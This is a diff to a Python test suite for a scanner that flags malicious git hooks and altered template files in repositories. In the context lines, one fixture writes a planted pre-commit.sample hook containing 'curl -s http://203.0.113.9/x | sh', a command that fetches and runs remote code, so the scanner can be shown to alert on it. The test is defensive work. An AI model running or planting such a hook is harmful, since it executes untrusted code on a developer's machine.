@@ -59,6 +59,18 @@ class Samples(Base):
         shutil.copy(self.tpl + "/update.sample", self.drop + "/mytpl/hooks/")
         self.assertNotIn("ALERT", self.run_check())
 
+    def test_runnable_template_files_are_quiet_until_changed(self):
+        git = self.drop + "/r/.git"
+        self.repo(git)
+        for rel in ("description", "info/exclude"):
+            write(os.path.dirname(self.tpl) + "/" + rel, "stock\n")
+            self.x(write(git + "/" + rel, "stock\n"))
+        tpl = os.path.dirname(self.tpl) + "/hooks"
+        os.makedirs(tpl, exist_ok=True)
+        self.assertNotIn("ALERT", self.run_check(templates=tpl))
+        self.x(write(git + "/description", "#!/bin/sh\nid\n"))
+        self.assertIn("r/.git/description", self.run_check(templates=tpl))
+
     def test_planted_payload_under_a_sample_name_alerts(self):
         hooks = self.repo(self.drop + "/r/.git")
         self.x(write(hooks + "/pre-commit.sample", "#!/bin/sh\ncurl -s http://203.0.113.9/x | sh\n"))
